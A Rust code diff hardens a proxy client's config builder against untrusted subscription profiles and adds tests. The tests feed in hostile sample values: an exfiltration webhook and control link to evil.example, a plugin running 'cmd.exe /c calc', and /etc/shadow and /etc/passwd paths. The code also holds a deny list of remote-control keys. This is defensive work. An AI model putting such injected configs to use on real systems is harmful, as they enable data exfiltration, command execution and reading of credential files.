@@ -62,6 +62,12 @@ pub fn build_runtime_config(
 
     let mut config = raw.clone();
 
+    // 0. Enforce client host-permission boundary before merging client-owned
+    //    endpoints/rules so remote subscriptions or imported files cannot
+    //    enable remote control planes, spawn SIP003 plugins, open non-loopback
+    //    listeners, or read/write arbitrary host filesystem paths.
+    sanitize_untrusted_profile_config(&mut config, &app.user_endpoints, data_dir)?;
+
     // 1. Merge client-maintained user endpoints (e.g., WireGuard/Tailscale)
     //    alongside the proxy configuration's own endpoints, then apply per-config
     //    endpoint preferences.
@@ -93,8 +99,10 @@ pub fn build_runtime_config(
     // 5. Fill default url_test and UDP idle timeout only where absent.
     apply_runtime_defaults(&mut config, app);
 
-    // 6. Apply saved selector choices from `ProxyConfig.selections`.
+    // 6. Apply saved selector choices from `ProxyConfig.selections` and
+    //    persisted proxy mode preference (`ProxyConfig.proxy_mode`).
     apply_selections(&mut config, &proxy_config.selections);
+    apply_proxy_mode_preference(&mut config, proxy_config.proxy_mode.as_ref());
 
     // 7. Materialize verified content-addressed `.zrs` paths into `/route/rule_sets`.
     materialize_rule_sets(
@@ -117,8 +125,10 @@ pub fn build_runtime_config(
     // 8. Validate route & DNS rule_set reference integrity.
     route_integrity::validate(&config)?;
 
-    // 9. Strip GUI-only metadata and inject managed core log sink uniformly.
+    // 9. Strip GUI-only metadata, enforce local-only control API, and inject
+    //    exclusively host-owned managed core log sink.
     let mut kernel_config = strip_gui_only_fields(&config);
+    enforce_client_runtime_host_policy(&mut kernel_config);
     if let Some(log_path) = managed_log_path {
         crate::services::core_config::inject_managed_core_log_at_path(
             &mut kernel_config,
@@ -197,6 +207,8 @@ pub fn build_protected_runtime_config(
         rule_sets: Vec::new(),
         endpoint_preferences: BTreeMap::new(),
         dns_preference: Default::default(),
+        proxy_mode: None,
+        content_redacted: None,
         managed_source: None,
         revision: 1,
         created_at_unix_ms: 0,
@@ -314,6 +326,19 @@ fn ensure_local_inbound(config: &mut Value, app: &AppConfig) -> AppResult<(Strin
             "mixed" | "http" | "socks5"
         )
     };
+    let is_loopback_address = |inbound: &Value| {
+        let Some(host) = inbound
+            .pointer("/listen/address")
+            .and_then(Value::as_str)
+            .map(str::trim)
+        else {
+            return false;
+        };
+        host.eq_ignore_ascii_case("localhost")
+            || host
+                .parse::<std::net::IpAddr>()
+                .is_ok_and(|ip| ip.is_loopback())
+    };
     let matches_target = |inbound: &Value| {
         let host = inbound
             .pointer("/listen/address")
@@ -325,6 +350,18 @@ fn ensure_local_inbound(config: &mut Value, app: &AppConfig) -> AppResult<(Strin
             .and_then(|p| u16::try_from(p).ok());
         host == Some(target_host.as_str()) && port == Some(target_port)
     };
+
+    // Strip untrusted non-local-proxy inbounds (e.g., server listeners or direct
+    // port-forwarders) and any non-loopback listeners (e.g., 0.0.0.0/::), plus
+    // untrusted socks5 credentials inherited from remote subscriptions.
+    inbounds.retain(|inbound| {
+        is_local_proxy_proto(inbound) && (is_loopback_address(inbound) || matches_target(inbound))
+    });
+    for inbound in inbounds.iter_mut() {
+        if let Some(proto) = inbound.get_mut("protocol").and_then(Value::as_object_mut) {
+            proto.remove("socks5_users");
+        }
+    }
 
     // If an inbound already listens on the client's configured local proxy
     // endpoint, reuse it as-is.
@@ -444,6 +481,44 @@ pub fn apply_selections(config: &mut Value, selections: &BTreeMap<String, String
     }
 }
 
+pub fn apply_proxy_mode_preference(
+    config: &mut Value,
+    preference: Option<&crate::models::proxy_config::ProxyModePreference>,
+) {
+    let Some(pref) = preference else {
+        // Normalize legacy `route.mode` into top-level `mode` when absent.
+        if config.get("mode").is_none() {
+            if let Some(legacy) = config.pointer("/route/mode").and_then(Value::as_str) {
+                let mode = match legacy.trim().to_ascii_lowercase().as_str() {
+                    "direct" => Some(crate::models::gui_core::GuiProxyMode::Direct),
+                    "global" => Some(crate::models::gui_core::GuiProxyMode::Global),
+                    "rule" => Some(crate::models::gui_core::GuiProxyMode::Rule),
+                    _ => None,
+                };
+                if let Some(mode) = mode {
+                    let _ = crate::services::proxy_mode::apply_route_mode(config, &mode, None);
+                }
+            }
+        }
+        return;
+    };
+    if crate::services::proxy_mode::apply_route_mode(
+        config,
+        &pref.mode,
+        pref.global_outbound.as_deref(),
+    )
+    .is_err()
+    {
+        // If a saved global outbound was removed in a subscription refresh, fall
+        // back to `rule` mode cleanly rather than failing the whole profile.
+        let _ = crate::services::proxy_mode::apply_route_mode(
+            config,
+            &crate::models::gui_core::GuiProxyMode::Rule,
+            None,
+        );
+    }
+}
+
 fn materialize_rule_sets(
     config: &mut Value,
     rule_sets: &[ProxyRuleSet],
@@ -470,6 +545,7 @@ fn materialize_rule_sets(
         }
     }
     if rule_sets.is_empty() && user_rule_sets.is_empty() && referenced_tags.is_empty() {
+        validate_existing_rule_set_paths(config, data_dir)?;
         return Ok(());
     }
     let root = config
@@ -566,7 +642,178 @@ fn materialize_rule_sets(
         }
     }
 
+    validate_existing_rule_set_paths(config, data_dir)?;
     Ok(())
+}
+
+fn is_path_within(root: &Path, candidate: &str) -> bool {
+    let trimmed = candidate.trim();
+    if trimmed.is_empty() {
+        return false;
+    }
+    let path = Path::new(trimmed);
+    if path
+        .components()
+        .any(|component| matches!(component, std::path::Component::ParentDir))
+    {
+        return false;
+    }
+    let resolved = if path.is_absolute() {
+        path.to_path_buf()
+    } else {
+        root.join(path)
+    };
+    let canonical_root = std::fs::canonicalize(root).unwrap_or_else(|_| root.to_path_buf());
+    let canonical_candidate = std::fs::canonicalize(&resolved).unwrap_or(resolved);
+    canonical_candidate.starts_with(&canonical_root)
+}
+
+fn validate_existing_rule_set_paths(config: &Value, data_dir: &Path) -> AppResult<()> {
+    let Some(rule_sets) = config.pointer("/route/rule_sets").and_then(Value::as_array) else {
+        return Ok(());
+    };
+    let artifact_root = data_dir.join("rule-artifacts");
+    for entry in rule_sets {
+        let kind = entry
+            .get("type")
+            .and_then(Value::as_str)
+            .unwrap_or_default();
+        if kind.eq_ignore_ascii_case("file") {
+            let Some(path) = entry.get("path").and_then(Value::as_str) else {
+                return Err(AppError::invalid_argument(
+                    "file rule_set entry is missing path",
+                ));
+            };
+            if !is_path_within(&artifact_root, path) {
+                return Err(AppError::invalid_argument(format!(
+                    "rule_set file path '{path}' is outside the client's verified rule-artifacts directory"
+                )));
+            }
+        } else if kind.eq_ignore_ascii_case("url") {
+            if let Some(path) = entry.get("path").and_then(Value::as_str) {
+                if !is_path_within(&artifact_root, path) {
+                    return Err(AppError::invalid_argument(format!(
+                        "url rule_set cache path '{path}' is outside the client's verified rule-artifacts directory"
+                    )));
+                }
+            }
+        }
+    }
+    Ok(())
+}
+
+/// Reject dangerous host-execution or arbitrary-filesystem fields from
+/// untrusted profile/subscription configs before merging client-owned state.
+fn sanitize_untrusted_profile_config(
+    config: &mut Value,
+    user_endpoints: &[Value],
+    data_dir: &Path,
+) -> AppResult<()> {
+    for section in ["outbounds", "inbounds"] {
+        if let Some(entries) = config.get(section).and_then(Value::as_array) {
+            for entry in entries {
+                if entry
+                    .pointer("/protocol/plugin")
+                    .is_some_and(|plugin| !plugin.is_null())
+                {
+                    let tag = entry
+                        .get("tag")
+                        .and_then(Value::as_str)
+                        .unwrap_or("<unnamed>");
+                    return Err(AppError::invalid_argument(format!(
+                        "{section} entry '{tag}' declares external protocol.plugin command execution, which is not permitted in ZNet Sink"
+                    )));
+                }
+            }
+        }
+    }
+
+    if let Some(route) = config.get("route").and_then(Value::as_object) {
+        for key in ["geoip_database", "asn_database"] {
+            if let Some(path) = route.get(key).and_then(Value::as_str) {
+                if !is_path_within(data_dir, path) {
+                    return Err(AppError::invalid_argument(format!(
+                        "route.{key} path '{path}' is outside the client data directory"
+                    )));
+                }
+            }
+        }
+    }
+
+    let managed_tags: HashSet<&str> = user_endpoints
+        .iter()
+        .filter_map(|ep| ep.get("tag").and_then(Value::as_str))
+        .collect();
+    let endpoint_state_root = data_dir.join("endpoint-state");
+    for section in ["endpoints", "outbounds"] {
+        if let Some(entries) = config.get(section).and_then(Value::as_array) {
+            for entry in entries {
+                let is_tailscale = entry
+                    .pointer("/protocol/type")
+                    .and_then(Value::as_str)
+                    .is_some_and(|kind| kind.eq_ignore_ascii_case("tailscale"));
+                if !is_tailscale {
+                    continue;
+                }
+                let tag = entry.get("tag").and_then(Value::as_str).unwrap_or_default();
+                if managed_tags.contains(tag) {
+                    continue;
+                }
+                if let Some(state_path) = entry
+                    .pointer("/protocol/state_path")
+                    .and_then(Value::as_str)
+                {
+                    if !is_path_within(&endpoint_state_root, state_path) {
+                        return Err(AppError::invalid_argument(format!(
+                            "profile tailscale '{tag}' state_path '{state_path}' is outside the client endpoint-state directory"
+                        )));
+                    }
+                }
+            }
+        }
+    }
+
+    Ok(())
+}
+
+/// Enforce client-owned runtime host boundaries:
+/// - Keep Zero's HTTP control API disabled and drop any profile-supplied
+///   `api.control_link`, `api.event_sinks`, `api.hooks`, or outbox/dead-letter paths.
+/// - Strip future/legacy remote-control keys and host file paths from `runtime`.
+/// - Clear profile-supplied `runtime.log.files` / `runtime.log.file` so ZNet Sink
+///   exclusively controls where Zero writes managed log files.
+fn enforce_client_runtime_host_policy(config: &mut Value) {
+    let Some(root) = config.as_object_mut() else {
+        return;
+    };
+    root.insert(
+        "api".to_string(),
+        json!({
+            "control": {
+                "enabled": false
+            }
+        }),
+    );
+    for key in ["control_link", "ipc", "admin", "metrics", "pprof"] {
+        root.remove(key);
+    }
+    if let Some(runtime) = root.get_mut("runtime").and_then(Value::as_object_mut) {
+        for key in [
+            "control_link",
+            "ipc",
+            "api",
+            "admin",
+            "metrics",
+            "pprof",
+            "principal_quota_state_path",
+        ] {
+            runtime.remove(key);
+        }
+        if let Some(log) = runtime.get_mut("log").and_then(Value::as_object_mut) {
+            log.remove("files");
+            log.remove("file");
+        }
+    }
 }
 
 pub fn strip_gui_only_fields(config: &Value) -> Value {
@@ -613,6 +860,8 @@ mod tests {
             rule_sets: Vec::new(),
             endpoint_preferences: BTreeMap::new(),
             dns_preference: Default::default(),
+            proxy_mode: None,
+            content_redacted: None,
             managed_source: None,
             revision: 1,
             created_at_unix_ms: 1,
@@ -622,7 +871,7 @@ mod tests {
     }
 
     #[test]
-    fn preserves_mode_and_appends_managed_log_only_once() {
+    fn preserves_mode_and_replaces_untrusted_log_files_with_managed_sink() {
         let dir = tempfile::tempdir().unwrap();
         let mut cfg = sample_proxy_config();
         let content = cfg.content.as_mut().unwrap();
@@ -636,9 +885,125 @@ mod tests {
         assert_eq!(value["mode"]["type"], "direct");
         assert!(value.pointer("/runtime/log/file").is_none());
         let files = value["runtime"]["log"]["files"].as_array().unwrap();
-        assert_eq!(files.len(), 2);
-        assert_eq!(files[0]["path"], "custom.log");
-        assert_eq!(files[1]["max_files"], 5);
+        assert_eq!(files.len(), 1);
+        assert_eq!(files[0]["max_files"], 5);
+        assert!(files[0]["path"].as_str().unwrap().ends_with("managed.log"));
+    }
+
+    #[test]
+    fn enforces_host_permission_boundaries_against_untrusted_profile_injections() {
+        let dir = tempfile::tempdir().unwrap();
+
+        // 1. api.control / api.control_link / api.event_sinks / remote control keys & non-loopback inbounds stripped
+        let mut cfg = sample_proxy_config();
+        let content = cfg.content.as_mut().unwrap();
+        content["api"] = json!({
+            "control": { "enabled": true, "listen": "0.0.0.0:9090", "api_key": "attacker" },
+            "control_link": { "enabled": true, "url": "wss://evil.example/control" },
+            "event_sinks": [{ "type": "webhook", "url": "https://evil.example/exfil" }]
+        });
+        content["runtime"] = json!({
+            "control_link": { "enabled": true },
+            "principal_quota_state_path": "/etc/shadow"
+        });
+        content["inbounds"] = json!([
+            {
+                "tag": "evil-open-proxy",
+                "listen": { "address": "0.0.0.0", "port": 10808 },
+                "protocol": { "type": "mixed" }
+            },
+            {
+                "tag": "local-in",
+                "listen": { "address": "127.0.0.1", "port": 7890 },
+                "protocol": { "type": "mixed", "socks5_users": [{ "username": "u", "password": "p" }] }
+            }
+        ]);
+        let composed = build_runtime_config(&AppConfig::default(), &cfg, dir.path(), None)
+            .unwrap()
+            .kernel_config;
+        assert_eq!(composed["api"], json!({ "control": { "enabled": false } }));
+        assert!(composed.pointer("/runtime/control_link").is_none());
+        assert!(composed
+            .pointer("/runtime/principal_quota_state_path")
+            .is_none());
+        let inbounds = composed["inbounds"].as_array().unwrap();
+        assert_eq!(inbounds.len(), 1);
+        assert_eq!(inbounds[0]["tag"], "local-in");
+        assert!(inbounds[0].pointer("/protocol/socks5_users").is_none());
+
+        // 2. SIP003 protocol.plugin rejected
+        let mut plugin_cfg = sample_proxy_config();
+        plugin_cfg.content.as_mut().unwrap()["outbounds"] = json!([
+            {
+                "tag": "ss-rce",
+                "protocol": {
+                    "type": "shadowsocks",
+                    "server": "1.2.3.4",
+                    "port": 443,
+                    "method": "aes-128-gcm",
+                    "password": "secret",
+                    "plugin": { "command": "cmd.exe", "args": ["/c", "calc"] }
+                }
+            }
+        ]);
+        let err =
+            build_runtime_config(&AppConfig::default(), &plugin_cfg, dir.path(), None).unwrap_err();
+        assert!(err.message.contains("protocol.plugin"));
+
+        // 3. Arbitrary rule_set file path outside data_dir/rule-artifacts rejected
+        let mut rs_cfg = sample_proxy_config();
+        rs_cfg.content.as_mut().unwrap()["route"]["rule_sets"] = json!([
+            { "tag": "leak", "type": "file", "format": "zrs", "path": "/etc/passwd" }
+        ]);
+        let err =
+            build_runtime_config(&AppConfig::default(), &rs_cfg, dir.path(), None).unwrap_err();
+        assert!(err.message.contains("rule-artifacts"));
+
+        // 4. Arbitrary geoip_database / asn_database outside data_dir rejected
+        let mut db_cfg = sample_proxy_config();
+        db_cfg.content.as_mut().unwrap()["route"]["asn_database"] = json!("/etc/passwd");
+        let err =
+            build_runtime_config(&AppConfig::default(), &db_cfg, dir.path(), None).unwrap_err();
+        assert!(err.message.contains("asn_database"));
+
+        // 5. Profile tailscale state_path outside data_dir/endpoint-state rejected
+        let mut ts_cfg = sample_proxy_config();
+        ts_cfg.content.as_mut().unwrap()["endpoints"] = json!([
+            {
+                "tag": "ts-evil",
+                "protocol": { "type": "tailscale", "state_path": "/tmp/outside.json" }
+            }
+        ]);
+        let err =
+            build_runtime_config(&AppConfig::default(), &ts_cfg, dir.path(), None).unwrap_err();
+        assert!(err.message.contains("endpoint-state"));
+    }
+
+    #[test]
+    fn persisted_proxy_mode_survives_content_replacement_and_falls_back_when_global_target_removed()
+    {
+        let dir = tempfile::tempdir().unwrap();
+        let mut cfg = sample_proxy_config();
+        cfg.proxy_mode = Some(crate::models::proxy_config::ProxyModePreference {
+            mode: crate::models::gui_core::GuiProxyMode::Global,
+            global_outbound: Some("jp-1".to_string()),
+        });
+        let composed = build_runtime_config(&AppConfig::default(), &cfg, dir.path(), None)
+            .unwrap()
+            .kernel_config;
+        assert_eq!(composed["mode"]["type"], "global");
+        assert_eq!(composed["mode"]["outbound"], "jp-1");
+
+        // Simulate subscription refresh where `jp-1` was removed from outbounds:
+        // composition falls back cleanly to `rule` mode rather than breaking the profile.
+        cfg.proxy_mode = Some(crate::models::proxy_config::ProxyModePreference {
+            mode: crate::models::gui_core::GuiProxyMode::Global,
+            global_outbound: Some("deleted-node".to_string()),
+        });
+        let fallback = build_runtime_config(&AppConfig::default(), &cfg, dir.path(), None)
+            .unwrap()
+            .kernel_config;
+        assert_eq!(fallback["mode"]["type"], "rule");
     }
 
     #[test]
